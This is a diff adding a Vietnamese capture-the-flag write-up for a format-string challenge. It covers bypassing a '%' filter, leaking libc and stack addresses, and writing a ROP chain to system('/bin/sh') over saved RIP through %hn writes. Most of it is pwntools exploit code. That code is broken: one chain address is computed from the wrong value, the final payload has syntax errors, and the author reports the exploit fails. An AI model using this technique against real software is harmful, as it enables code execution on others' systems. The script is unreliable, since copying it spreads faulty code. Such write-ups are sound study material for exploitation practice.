@@ -992,3 +992,163 @@ p.interactive()
 - Thứ nhất là lỗi Format String. Vì `printf(dest)` là in ra chuỗi "You sang: " nhưng do không có byte null để dừng in, printf sẽ tiếp tục đọc sang xuống dưới là biến `v5`. Mà `v5` là được copy từ `buf` qua nên em chỉ việc nhập Format String của em vào `buf` thôi
 - Nhưng cần phải bypass kiểm tra byte cấm %. Do chương trình dùng `strchr` để kiểm tra và cũng chỉ kiểm tra `buf` chứ không kiểm tra `v5`, mà hàm đó sẽ ngắt khi gặp null byte. Nên em sẽ nhập byte `\n` vào đầu `buf`, khi chạy byte `\n` sẽ biến thành null byte đồng thời ngắt luôn kiểm tra `strchr`
 - Còn has_format_conversion nó kiểm tra `dest` và sang `v5` luôn nên em phỉa dùng cách khác để leak địa chỉ libc chứ không thể leak địa chỉ bằng %p 
+
+# Lớp bảo vệ
+<img width="835" height="267" alt="Screenshot 2026-12-30 201857" src="https://github.com/user-attachments/assets/e9e35c07-22b3-41d7-a5ec-db4b0236da79" />
+
+# Khai thác
+- Vì không leak được địa chỉ từ hàm sing() nên em chuyển sang hàm khác để kiểm tra
+
+<img width="1355" height="235" alt="Screenshot 2026-12-30 202237" src="https://github.com/user-attachments/assets/2e0faad5-48f6-417b-b643-bae9e996aede" />
+
+- Em chạy thử đến sau khi read của hàm shoutout() thì tìm thấy luôn libc của puts ngay trên Stack. Giờ chỉ cần nhập cho chuỗi nối tới libc và in ra
+
+### LEAK LIBC
+```py
+### LEAK LIBC 0x1db799
+p.sendlineafter(b'choice: ', b'1')
+p.sendafter(b'name: ', b'A'*0x28)
+
+p.recvuntil(b'A'*0x28)
+libc_leak = u64(p.recvn(6) + b'\x00\x00')
+log.info("LIBC LEAK: " + hex(libc_leak))
+libc.address = libc_leak - 0x8ea5a
+log.info("LIBC BASE: " + hex(libc.address))
+```
+- Leak được libc rồi, giờ em cần tìm cách lấy được shell từ lỗi Format String.
+- Không có hàm nào để tạo shell hay in flag có sẵn trong file binary. Nên giờ em chỉ còn cách ghi đè saved-rip bằng 1 chuỗi gadget và nhảy vào system()
+
+<img width="977" height="157" alt="Screenshot 2026-12-30 203222" src="https://github.com/user-attachments/assets/fa89b59f-3dda-4b54-a77f-b169e5d7828b" />
+
+- Ban đầu em định ghi đè mỗi one_gadget vào saved-rip hàm sing() thôi, nhưng xem thì chỉ có mỗi 1 cái duy nhất, mà em kiểm tra thì cũng không thỏa điều kiện nên không dùng cách này được
+- Em sẽ quay lại cách ghi chuỗi gadget và nhảy vào system của em
+- Nhưng để ghi đè được saved-rip thì em cần phải leak được Stack. Trên Stack của shoutout() có sẵn địa chỉ Stack luôn nên em dùng cách cũ để leak
+
+### Leak Stack
+```py
+p.sendlineafter(b'choice: ', b'1')
+p.sendafter(b'name: ', b'A'*0x20)
+
+p.recvuntil(b'A'*0x20)
+stack_leak = u64(p.recvn(6) + b'\x00\x00')
+log.info("STACK LEAK: " + hex(stack_leak))
+```
+
+- Leak được Stack rồi thì em sẽ chuẩn bị các địa chỉ và gadget cần thiết
+
+### PREPARE
+```py
+pop_rdi = 0x000000000011b9ba + libc.address
+binsh = next(libc.search(b'/bin/sh'))
+ret = 0x00000000000289fe + libc.address            //thêm ret để Stack chia hết cho 16
+system = libc.sym['system']
+rip = stack_leak + 0x18                        //saved-rip
+package1 = {
+    (pop_rdi >> 0) & 0xffff:rip,
+    (pop_rdi >> 16) & 0xffff:rip + 2,
+    (pop_rdi >> 32) & 0xffff:rip + 4,
+    (binsh >> 48) & 0xffff:rip + 6,
+
+}
+order1 = sorted(package1, key=package1.get)
+package2 = {
+    (binsh >> 0) & 0xffff:rip +8,
+    (binsh >> 16) & 0xffff:rip + 10,
+    (binsh >> 32) & 0xffff:rip + 12,
+    (binsh >> 48) & 0xffff:rip + 14,
+
+
+}
+order2 = sorted(package2)
+
+package3 = {
+    (ret >> 0) & 0xffff:rip + 16,
+    (ret >> 16) & 0xffff:rip + 18,
+    (ret >> 32) & 0xffff:rip + 20,
+    (ret >> 48) & 0xffff:rip + 22,
+
+}
+order3 = sorted(package3)
+
+package4 = {
+    (system >> 0) & 0xffff:rip + 24,
+    (system >> 16) & 0xffff:rip + 26,
+    (system >> 32) & 0xffff:rip + 28,
+    (system >> 48) & 0xffff:rip + 30,
+
+}
+order4 = sorted(package4)
+```
+
+- Sau khi chuẩn bị xong, em sẽ tiến hành ghi đè lần lượt các địa chỉ rip+24, rip+16, rip+8, rip là system, ret, /bin/sh, pop rdi.
+- Vì buffer không đủ để em ghi 1 lần hết các địa chỉ, nên em sẽ chia ra 4 lần gọi hàm sing() là 4 lần Format String
+- Và vì không thể ghi hết 1 lần nên pop rdi bắt buộc phải ghi ở lần cuối để các lần trước có thể quay lại được hàm main()
+
+### OVERWRITE
+```py
+payload = b'A\n'
+payload += f'%{(order4[0]-12)% 0x10000}c%16$hn'.encode()
+payload += f'%{order4[1]-order4[0]}c%17$hn'.encode()
+payload += f'%{order4[2]-order4[1]}c%18$hn'.encode()
+payload += f'%{order4[3]-order4[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package4[order4[0]])
+payload += p64(package4[order4[1]])
+payload += p64(package4[order4[2]])
+payload += p64(package4[order4[3]])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+### RET OVERWRITE
+payload = b'A\n'
+payload += f'%{(order3[0]-12)% 0x10000}c%16$hn'.encode()
+payload += f'%{order3[1]-order3[0]}c%17$hn'.encode()
+payload += f'%{order3[2]-order3[1]}c%18$hn'.encode()
+payload += f'%{order3[3]-order3[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package3[order3[0]])
+payload += p64(package3[order3[1]])
+payload += p64(package3[order3[2]])
+payload += p64(package3[order3[3]])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+### /BIN/SH OVERWRITE
+payload = b'A\n'
+payload += f'%{(order2[0]-12)% 0x10000}c%16$hn'.encode()
+payload += f'%{order2[1]-order2[0]}c%17$hn'.encode()
+payload += f'%{order2[2]-order2[1]}c%18$hn'.encode()
+payload += f'%{order2[3]-order2[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package2[order2[0]])
+payload += p64(package2[order2[1]])
+payload += p64(package2[order2[2]])
+payload += p64(package2[order2[3]])
+
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+### POP RDI OVERWRITE
+
+payload = b'A\n'
+payload += f'%{[order1[0]-12)%0x10000}c%16$hn'.encode()
+payload += f'%{([order1[1]-[order1[0]}c%17$hn'.encode()
+payload += f'%{([order1[2]-[order1[1]}c%$hn'.encode()
+payload += f'%{([order1[3]-[order1[2]}c%19$hn'.encode()
+payload = payload.ljust(64, b'\x00')
+payload += p64(package1[order1[0]])
+payload += p64(package1[order1[1]])
+payload += p64(package1[order1[2]])
+payload += p64(package1[order1[3]])
+
+p.sendlineafter(b'choice: ', b'2')
+p.sendlineafter(b'lyrics: ', payload)
+
+```
+- Em đã tính đúng vị trí trỏ vào để ghi đè địa chỉ nhưng lúc chạy thì bị lỗi.
+- Cụ thể là địa chỉ chuỗi /bin/sh bị ghi sai
+
+
